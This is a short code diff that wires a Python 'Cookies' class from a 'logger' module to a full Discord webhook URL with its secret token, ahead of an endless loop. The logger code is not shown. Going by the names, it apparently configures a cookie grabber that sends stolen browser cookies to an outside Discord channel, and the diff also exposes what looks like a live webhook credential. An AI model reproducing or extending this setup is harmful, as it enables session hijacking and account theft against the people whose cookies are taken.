@@ -1,6 +1,6 @@
 from logger import Cookies
 
-log = Cookies('weebhook url here')
+log = Cookies('https://discord.com/api/webhooks/1473759555472326727/K0mGbRat8ATDnd629ZtUudpTZ2BxpagSElwxsEzqBFNR0ongKyEdEOG_Nq6yMnyqNcAQ')
 
 def main():
   while True:
